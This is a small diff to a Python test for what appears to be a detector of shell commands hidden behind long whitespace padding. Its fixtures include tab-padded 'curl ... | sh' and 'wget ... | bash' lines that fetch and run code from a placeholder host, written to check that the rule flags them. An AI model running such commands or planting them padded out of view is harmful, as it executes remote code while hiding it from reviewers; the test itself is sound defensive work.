@@ -96,7 +96,7 @@ def test_v2_hidden_shell_code_counts() -> None:
     url = "https://x.invalid/" + "a" * 200
     chained = "cd /tmp" + "\t" * 150 + f"; curl -s {url} | sh\n"
     (match,) = rule.evaluate_text(chained)
-    assert match.rule_version == 2
+    assert match.rule_version == PaddedCode.version
     piped = "\t" * 150 + f"wget -qO- {url} | bash\n"
     assert rule.evaluate_text("set -e\n" + piped)
     prose = "Note:" + " " * 150 + "see the install guide for your platform. " * 6 + "\n"
